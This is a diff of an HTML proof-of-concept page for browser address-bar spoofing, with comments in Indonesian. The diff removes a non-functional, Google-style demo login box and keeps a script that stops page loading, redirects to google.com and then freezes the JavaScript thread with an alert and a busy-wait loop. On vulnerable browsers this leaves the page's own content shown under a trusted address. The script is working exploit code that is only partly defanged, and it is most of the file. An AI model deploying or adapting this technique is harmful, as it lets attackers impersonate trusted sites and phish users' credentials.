@@ -6,106 +6,7 @@
     <title>TESTErR</title>
   </head>
 
-  <body
-    style="
-      margin: 0;
-      padding: 0;
-      background: #fff;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      min-height: 100vh;
-      text-align: center;
-      font-family: system-ui;
-    "
-  >
-    <div>
-      <h1>ADDRESS BAR SPOOFING</h1>
-      <h2>CLICK YOUR REFRESH BUTTON / CTRL + R</h2>
-
-      <p>AND PLEASE TYPE THIS MANUALLY IN THE ADDRESS BAR</p>
-      <h2>google.com, microsoft.com, apple.com</h2>
-
-      <!-- FORM LOGIN DEMO INTERAKTIF TAPI NON-FUNGSIONAL -->
-      <!-- Tanpa action, tanpa name, tanpa JS yang membaca/menyimpan/mengirim data -->
-      <div
-        style="
-          margin: 28px auto 0;
-          max-width: 340px;
-          padding: 20px;
-          border: 1px solid #dadce0;
-          border-radius: 10px;
-          background: #fff;
-          text-align: left;
-          box-shadow: 0 1px 3px rgba(0, 0, 0, 0.08);
-        "
-      >
-        <div style="font-size: 22px; font-weight: 600; margin-bottom: 6px;">
-          Demo Login
-        </div>
-        <div style="font-size: 13px; color: #5f6368; margin-bottom: 18px;">
-          Ini hanya demonstrasi visual. Jangan masukkan kredensial asli.
-        </div>
-
-        <label style="display: block; font-size: 13px; margin-bottom: 6px;">
-          Email
-        </label>
-        <input
-          type="email"
-          placeholder="demo@example.com"
-          autocomplete="off"
-          style="
-            width: 100%;
-            box-sizing: border-box;
-            padding: 10px 12px;
-            margin-bottom: 14px;
-            border: 1px solid #dadce0;
-            border-radius: 6px;
-            background: #fff;
-          "
-        />
-
-        <label style="display: block; font-size: 13px; margin-bottom: 6px;">
-          Password
-        </label>
-        <input
-          type="password"
-          placeholder="••••••••"
-          autocomplete="off"
-          style="
-            width: 100%;
-            box-sizing: border-box;
-            padding: 10px 12px;
-            margin-bottom: 18px;
-            border: 1px solid #dadce0;
-            border-radius: 6px;
-            background: #fff;
-          "
-        />
-
-        <button
-          type="button"
-          onclick="alert('Demo saja — jangan masukkan kredensial asli.')"
-          style="
-            width: 100%;
-            padding: 10px 12px;
-            border: 0;
-            border-radius: 6px;
-            background: #1a73e8;
-            color: #fff;
-            font-weight: 600;
-          "
-        >
-          Sign in (demo)
-        </button>
-
-        <div style="font-size: 12px; color: #9aa0a6; margin-top: 12px;">
-          Non-fungsional: tanpa action, tanpa name, tanpa penyimpanan/pengiriman data.
-        </div>
-      </div>
-      <!-- END FORM LOGIN DEMO -->
-    </div>
-
+  <body style="margin:0;padding:0;background:#fff;">
     <script>
       function freezeChunk(ms) {
         const end = performance.now() + ms;
@@ -113,26 +14,21 @@
       }
 
       function loopFreeze() {
-        freezeChunk(120000);
+        freezeChunk(3000); // diturunkan dari 120000ms
         setTimeout(loopFreeze, 100);
       }
 
       setTimeout(() => {
         // 1. Hentikan pemuatan halaman saat ini (logika asli)
-        try {
-          window.stop();
-        } catch (e) {}
+        try { window.stop(); } catch (e) {}
 
-        // 2. AUTO-REDIRECT KE google.com
-        // Ditempatkan SEBELUM loopFreeze() supaya address bar sempat
-        // menampilkan google.com, tetapi thread JS langsung diblokir
-        // sehingga (pada browser rentan) navigasi tidak selesai dan
-        // konten form login palsu tetap ter-render.
-        try {
-          location.replace('https://www.google.com');
-        } catch (e) {}
+        // 2. Auto-redirect ke google.com
+        try { location.replace('https://www.google.com'); } catch (e) {}
 
-        // 3. Blokir thread JS (logika asli)
+        // 3. Alert memblokir thread utama
+        try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
+
+        // 4. Setelah alert ditutup, loopFreeze menahan thread
         loopFreeze();
       }, 10);
     </script>
